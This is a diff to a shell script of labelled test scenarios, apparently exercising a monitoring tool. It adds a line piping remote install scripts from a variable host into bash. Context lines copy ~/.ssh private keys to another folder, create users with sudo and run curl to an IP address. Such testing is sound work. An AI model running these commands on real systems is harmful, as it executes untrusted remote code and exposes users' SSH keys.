@@ -72,6 +72,7 @@ printf '#include <stdlib.h>\nint main(void){return system("curl -fsS http://203.
 use "a program of my own that goes online" 'cd c && cc net.c -o net && ./net && sleep 10'
 use "users and passwords" 'sudo useradd -r -s /usr/sbin/nologin svc 2>/dev/null || sudo adduser -S svc; echo "sam:made-up-1" | sudo chpasswd'
 old_files ~/work/repo ~/work/prose ~/work/old ~/work/web/node_modules ~/work/moved ~/work/packed
+use "shells fed by pipes" 'curl -fsS http://$far:8000/install.sh | bash; curl -fsS http://$far:8000/install.sh | tee ~/work/kept.sh | sh; cat ~/work/kept.sh | sh; echo "echo hi" | bash -s; printf "id\n" | sh -s >/dev/null'
 use "keys copied by hand" 'mkdir -p ~/stick && cp -r ~/.ssh ~/stick/ && cp ~/.ssh/id_* ~/stick/ && tar cf ~/stick/keys.tar -C ~ .ssh && rsync -a ~/.ssh ~/stick/all/ && touch ~/.ssh/known_hosts && rsync -a ~/.ssh ~/stick/all/; sleep 4'
 use "make install" 'mkdir -p made && cd made && printf "#!/bin/sh\necho hello\n" >greet && printf "install:\n\tinstall -Dm755 greet /usr/local/bin/greet\n" >Makefile && sudo make -s install && sudo make -s install && printf "#!/bin/sh\necho hi\n" >greet && sudo make -s install && greet; sleep 4'
 use "a tool tried from an archive" 'mkdir -p /tmp/tool-2.0/bin && cp "$(readlink -f "$(command -v rsync)")" /tmp/tool-2.0/bin/rsync && /tmp/tool-2.0/bin/rsync --version'
